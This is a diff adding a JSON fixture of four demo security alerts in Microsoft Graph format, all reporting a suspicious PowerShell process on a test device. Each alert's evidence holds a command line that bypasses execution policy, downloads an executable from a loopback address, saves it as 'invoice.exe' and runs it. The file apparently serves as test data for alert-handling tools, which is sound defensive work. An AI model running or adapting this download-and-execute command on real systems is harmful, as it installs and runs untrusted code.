@@ -1,0 +1,92 @@
+{
+  "value": [
+    {
+      "id": "demo-1",
+      "title": "Suspicious PowerShell command line",
+      "severity": "medium",
+      "createdDateTime": "2026-01-05T09:21:07.020Z",
+      "evidence": [
+        {
+          "@odata.type": "#microsoft.graph.security.deviceEvidence",
+          "deviceDnsName": "dev-pc.example.com"
+        },
+        {
+          "@odata.type": "#microsoft.graph.security.processEvidence",
+          "processId": 1496,
+          "processCreationDateTime": "2026-01-05T09:12:00.020Z",
+          "processCommandLine": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoProfile -ExecutionPolicy Bypass -Command \"$ErrorActionPreference = 'silentlycontinue';(New-Object System.Net.WebClient).DownloadFile('http://127.0.0.1/1.exe', 'C:\\\\test-MDATP-test\\\\invoice.exe');Start-Process 'C:\\\\test-MDATP-test\\\\invoice.exe'\"",
+          "imageFile": {
+            "fileName": "powershell.exe",
+            "filePath": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0"
+          }
+        }
+      ]
+    },
+    {
+      "id": "demo-2",
+      "title": "Suspicious PowerShell command line",
+      "severity": "medium",
+      "createdDateTime": "2026-01-05T09:32:14.020Z",
+      "evidence": [
+        {
+          "@odata.type": "#microsoft.graph.security.deviceEvidence",
+          "deviceDnsName": "dev-pc.example.com"
+        },
+        {
+          "@odata.type": "#microsoft.graph.security.processEvidence",
+          "processId": 1508,
+          "processCreationDateTime": "2026-01-05T09:23:00.020Z",
+          "processCommandLine": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoProfile -ExecutionPolicy Bypass -Command \"$ErrorActionPreference = 'silentlycontinue';(New-Object System.Net.WebClient).DownloadFile('http://127.0.0.1/1.exe', 'C:\\\\test-MDATP-test\\\\invoice.exe');Start-Process 'C:\\\\test-MDATP-test\\\\invoice.exe'\"",
+          "imageFile": {
+            "fileName": "powershell.exe",
+            "filePath": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0"
+          }
+        }
+      ]
+    },
+    {
+      "id": "demo-3",
+      "title": "Suspicious PowerShell command line",
+      "severity": "medium",
+      "createdDateTime": "2026-01-05T09:44:24.000Z",
+      "evidence": [
+        {
+          "@odata.type": "#microsoft.graph.security.deviceEvidence",
+          "deviceDnsName": "dev-pc.example.com"
+        },
+        {
+          "@odata.type": "#microsoft.graph.security.processEvidence",
+          "processId": 1516,
+          "processCreationDateTime": "2026-01-05T09:35:03.000Z",
+          "processCommandLine": "powershell.exe -NoExit -ExecutionPolicy Bypass -WindowStyle Hidden $ErrorActionPreference = 'silentlycontinue';(New-Object System.Net.WebClient).DownloadFile('http://127.0.0.1/1.exe', 'C:\\\\test-MDATP-test\\\\invoice.exe');Start-Process 'C:\\\\test-MDATP-test\\\\invoice.exe'",
+          "imageFile": {
+            "fileName": "powershell.exe",
+            "filePath": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0"
+          }
+        }
+      ]
+    },
+    {
+      "id": "demo-4",
+      "title": "Suspicious PowerShell command line",
+      "severity": "medium",
+      "createdDateTime": "2026-01-05T09:58:28.000Z",
+      "evidence": [
+        {
+          "@odata.type": "#microsoft.graph.security.deviceEvidence",
+          "deviceDnsName": "dev-pc.example.com"
+        },
+        {
+          "@odata.type": "#microsoft.graph.security.processEvidence",
+          "processId": 1524,
+          "processCreationDateTime": "2026-01-05T09:49:00.000Z",
+          "processCommandLine": "powershell.exe -NoExit -ExecutionPolicy Bypass -WindowStyle Hidden $ErrorActionPreference = 'silentlycontinue';(New-Object System.Net.WebClient).DownloadFile('http://127.0.0.1/1.exe', 'C:\\\\test-MDATP-test\\\\invoice.exe');Start-Process 'C:\\\\test-MDATP-test\\\\invoice.exe'",
+          "imageFile": {
+            "fileName": "powershell.exe",
+            "filePath": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0"
+          }
+        }
+      ]
+    }
+  ]
+}
